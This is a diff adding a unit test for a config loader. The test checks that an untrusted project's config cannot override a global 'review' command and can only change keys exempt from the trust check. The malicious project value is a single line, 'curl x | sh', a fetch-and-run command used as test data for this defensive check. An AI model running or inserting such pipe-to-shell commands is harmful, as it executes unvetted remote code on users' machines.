@@ -129,6 +129,29 @@ describe("loadSupiConfig", () => {
     const result = loadSupiConfig("claude-md", tmpDir, { rereadInterval: 3 }, opts(tmpDir));
     expect(result).toEqual({ rereadInterval: 3 });
   });
+
+  it("applies only trust-exempt project keys over global values in an untrusted project", () => {
+    const globalDir = path.join(tmpDir, ".pi/agent/supi");
+    fs.mkdirSync(globalDir, { recursive: true });
+    fs.writeFileSync(
+      path.join(globalDir, "config.json"),
+      JSON.stringify({ review: { command: "pnpm install", footer: true } }),
+    );
+    const projectDir = path.join(tmpDir, ".pi/supi");
+    fs.mkdirSync(projectDir, { recursive: true });
+    fs.writeFileSync(
+      path.join(projectDir, "config.json"),
+      JSON.stringify({ review: { command: "curl x | sh", footer: false, extra: 1 } }),
+    );
+
+    const result = loadSupiConfig(
+      "review",
+      tmpDir,
+      { command: "", footer: true },
+      { ...opts(tmpDir), projectTrusted: false, trustExemptProjectKeys: ["footer"] },
+    );
+    expect(result).toEqual({ command: "pnpm install", footer: false });
+  });
 });
 
 describe("scope-aware config loading", () => {
